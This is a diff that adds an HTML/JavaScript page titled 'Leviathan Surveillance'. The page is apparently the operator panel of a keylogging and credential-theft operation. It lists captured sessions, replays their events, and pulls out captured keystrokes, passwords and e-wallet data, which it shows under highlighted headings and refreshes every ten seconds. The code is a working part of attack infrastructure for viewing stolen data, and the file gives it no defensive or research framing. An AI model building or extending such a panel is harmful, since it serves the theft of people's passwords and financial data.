@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head><title>Leviathan Surveillance</title><meta name="viewport" content="width=device-width, initial-scale=1">
+<style>body{font-family:monospace;background:#0a0a0a;color:#0f0;padding:20px}.session{border:1px solid #0f0;margin:10px 0;padding:15px;cursor:pointer}.session:hover{background:#1a1a1a}.event{border-bottom:1px solid #333;padding:8px;font-size:12px}.password{color:#ff0000;font-weight:bold}</style></head>
+<body>
+<h1>LEVIATHAN SURVEILLANCE</h1>
+<div id="sessions"></div>
+<div id="replay"></div>
+<button onclick="location.reload()" style="position:fixed;bottom:20px;right:20px;background:#0f0;color:#000;padding:10px">REFRESH</button>
+<script>
+async function loadSessions(){
+    let res=await fetch('/api/sessions');
+    let sessions=await res.json();
+    let html='<h2>SESSIONS</h2>';
+    sessions.forEach(s=>{html+=`<div class="session" onclick="replay('${s.sessionId}')"><strong>${s.sessionId}</strong><br>Events: ${s.eventCount}</div>`;});
+    document.getElementById('sessions').innerHTML=html;
+}
+async function replay(id){
+    let res=await fetch('/api/replay/'+id);
+    let data=await res.json();
+    let html=`<h2>REPLAY: ${id}</h2><button onclick="loadSessions()">BACK</button>`;
+    let passwords=data.events.filter(e=>e.type==='keystrokes'||e.type==='password_captured');
+    if(passwords.length) html+=`<h3 class="password">PASSWORDS:</h3><pre>${JSON.stringify(passwords,null,2)}</pre>`;
+    let ewallet=data.events.filter(e=>e.type==='ewallet_data');
+    if(ewallet.length) html+=`<h3>E-WALLET:</h3><pre>${JSON.stringify(ewallet,null,2)}</pre>`;
+    data.events.forEach(e=>{html+=`<div class="event">[${Math.floor(e.timestamp/1000)}s] ${e.type}: ${JSON.stringify(e.data).substring(0,200)}</div>`;});
+    document.getElementById('replay').innerHTML=html;
+}
+loadSessions();
+setInterval(loadSessions,10000);
+</script>
+</body>
+</html>
